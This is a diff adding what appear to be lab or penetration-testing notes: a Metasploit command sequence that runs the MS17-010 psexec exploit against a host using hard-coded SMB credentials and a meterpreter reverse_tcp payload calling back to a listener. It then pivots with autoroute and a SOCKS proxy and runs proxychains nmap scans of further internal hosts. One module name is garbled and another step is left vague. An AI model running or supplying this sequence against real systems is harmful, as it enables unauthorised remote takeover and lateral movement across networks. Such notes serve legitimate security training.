@@ -1,0 +1,23 @@
+msfconsole
+search ms17-010
+use exploit/windows/smb/ms17_010_ psexecoolin
+set payload windows/x64/meterpreter/reverse_tcp
+options
+set RHOST 192.168.0.117
+set SMBUSER forensic
+set SMBPASS admin
+set LHOST 192.168.0.139
+set LPORT 6622
+exploit
+
+search autoroute
+use post/multi/manage/autoroute
+options
+sessions
+set SESSION 1
+
+search socksproxy
+use that proxy module
+
+proxychains nmap -p 21,22,139,445 -sT -n -Pn 192.168.205.106
+proxychains nmap -p 21 -sT -n -Pn 192.168.56.110 -sV
